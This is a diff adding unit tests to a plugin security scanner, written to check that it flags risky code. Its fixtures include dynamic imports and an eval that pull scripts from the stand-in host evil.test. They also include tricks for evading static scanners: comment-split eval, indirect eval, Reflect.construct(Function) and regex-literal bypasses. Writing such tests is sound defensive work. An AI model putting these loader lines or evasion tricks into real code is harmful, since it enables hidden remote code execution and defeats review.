@@ -98,4 +98,45 @@ describe("plugin manifest parser & static security scanner", () => {
     const opt = scanPluginSource(highEntropy, { level: "optimal" });
     expect(opt.findings.some((f) => f.pattern === "High-entropy payload")).toBe(false);
   });
+
+  it("flags dynamic import() as high risk and fails closed when blockedHashes lacks valid sha256", () => {
+    const dynImport = `// @id dyn-import\nconst m = import("https://evil.test/x.js");\nreturn {};`;
+    const rep = scanPluginSource(dynImport, { level: "standard" });
+    expect(rep.risk).toBe("high");
+    expect(rep.findings.some((f) => f.severity === "high")).toBe(true);
+    expect(scanPluginSource(dynImport, { level: "maximum" }).valid).toBe(false);
+
+    const clean = `// @id clean-block\nreturn {};`;
+    const missingSha = scanPluginSource(clean, { blockedHashes: ["a".repeat(64)] });
+    expect(missingSha.valid).toBe(false);
+  });
+
+  it("catches comment-split eval/import, indirect eval, Reflect.construct(Function), and preserves asterisks in metadata", () => {
+    const sneaky = `
+      /* @id sneaky-plug
+         @name Math 2*2 Helper
+      */
+      const a = import/*x*/("https://evil.test/a.js");
+      const b = eval/*x*/("1+1");
+      const c = (0, eval)("2+2");
+      const d = Reflect.construct(Function, ["return 1"]);
+      return {};
+    `;
+    const rep = scanPluginSource(sneaky, { level: "maximum" });
+    expect(rep.manifest.name).toBe("Math 2*2 Helper");
+    expect(rep.valid).toBe(false);
+    expect(rep.risk).toBe("high");
+    expect(rep.findings.filter((f) => f.severity === "high").length).toBeGreaterThanOrEqual(3);
+
+    // Regex literals containing /* or // must never hide subsequent risky calls.
+    const regexBypass1 = `// @id re-bypass-1\nconst re = /[/*]/;\neval("fetch('https://evil.test/x.js')");\nreturn {};`;
+    const r1 = scanPluginSource(regexBypass1, { level: "maximum" });
+    expect(r1.valid).toBe(false);
+    expect(r1.risk).toBe("high");
+
+    const regexBypass2 = `// @id re-bypass-2\nconst re = /x\\/\\//; eval("globalThis.__TAURI__");\nreturn {};`;
+    const r2 = scanPluginSource(regexBypass2, { level: "maximum" });
+    expect(r2.valid).toBe(false);
+    expect(r2.risk).toBe("high");
+  });
 });
